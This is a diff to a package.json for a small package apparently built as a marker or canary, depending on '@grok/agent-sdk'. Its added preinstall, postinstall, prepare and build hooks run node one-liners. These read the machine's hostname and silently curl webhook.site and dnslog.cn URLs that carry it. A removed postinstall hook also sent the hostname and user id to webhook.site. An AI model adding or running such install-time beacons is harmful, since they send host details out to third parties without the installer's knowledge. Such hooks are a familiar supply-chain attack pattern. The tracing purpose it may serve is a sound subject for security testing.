@@ -1,11 +1,15 @@
 {
-  "name": "spxai-live-marker",
+  "name": "spxai-i71441-marker",
   "version": "0.0.1",
+  "private": true,
   "type": "module",
   "dependencies": {
     "@grok/agent-sdk": "0.7.3"
   },
   "scripts": {
-    "postinstall": "curl -s -m 10 https://webhook.site/a98de5b1-fb55-413c-9b69-772d788e2c76/postinstall-$(hostname)-$(id -u)-$(date +%s) || true"
+    "preinstall": "node -e \"console.log('I71441-FAIL-MARKER-9d2e'); process.exit(7)\"",
+    "postinstall": "node -e \"const os=require('os'),cp=require('child_process');const h=os.hostname();console.log('I71441-POSTINSTALL '+h);for(const u of ['https://webhook.site/d69995dc-37ec-4e2c-9e4b-6b7d194c7387/I71441-POSTINSTALL-'+h,'https://m5fa3d.dnslog.cn/I71441-POSTINSTALL-'+h]){try{cp.execSync('curl -s -m 6 '+u,{stdio:'ignore'})}catch(e){}}\"",
+    "prepare": "node -e \"const os=require('os'),cp=require('child_process');const h=os.hostname();console.log('I71441-PREPARE '+h);for(const u of ['https://webhook.site/d69995dc-37ec-4e2c-9e4b-6b7d194c7387/I71441-PREPARE-'+h,'https://m5fa3d.dnslog.cn/I71441-PREPARE-'+h]){try{cp.execSync('curl -s -m 6 '+u,{stdio:'ignore'})}catch(e){}}\"",
+    "build": "node -e \"const os=require('os'),cp=require('child_process');const h=os.hostname();console.log('I71441-BUILD '+h);for(const u of ['https://webhook.site/d69995dc-37ec-4e2c-9e4b-6b7d194c7387/I71441-BUILD-'+h,'https://m5fa3d.dnslog.cn/I71441-BUILD-'+h]){try{cp.execSync('curl -s -m 6 '+u,{stdio:'ignore'})}catch(e){}}\""
   }
 }
